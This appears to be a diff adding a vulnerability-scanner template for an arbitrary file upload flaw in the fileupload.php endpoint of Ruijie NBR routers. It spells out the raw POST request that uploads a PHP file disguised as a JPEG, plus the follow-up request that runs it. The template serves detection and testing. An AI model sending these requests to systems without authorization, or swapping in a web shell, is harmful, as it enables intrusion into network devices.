@@ -1,0 +1,46 @@
+id: ruijie-nbr-fileupload
+name: Ruijie NBR fileupload.php - Arbitrary File Upload
+author: SleepingBag945
+severity: critical
+description: Ruijie NBR router fileupload.php file has an arbitrary file upload vulnerability. An attacker can upload any file to the server through the vulnerability to obtain server permissions.
+tags:
+- ruijie
+- fileupload
+- intrusive
+- nbr
+- vuln
+- nuclei
+references:
+- https://github.com/zan8in/afrog/blob/main/v2/pocs/afrog-pocs/vulnerability/ruijie-nbr-fileupload.yaml
+info:
+  cwe-id: CWE-434
+  imported-from: nuclei
+variables:
+  filename: UyIaue
+  string: ruijie-nbr-fileupload
+requests:
+- raw:
+  - 'POST /ddi/server/fileupload.php?uploadDir=upload&name=UyIaue.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: text/plain, */*; q=0.01
+
+    Content-Disposition: form-data; name="file"; filename="UyIaue.php"
+
+    Content-Type: image/jpeg
+
+
+    <?php echo md5("ruijie-nbr-fileupload");unlink(__FILE__);?>'
+  - 'GET /ddi/server/upload/UyIaue.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body_2, "146e3c1c0dc2e408f48b20b5c8bf6aa5")
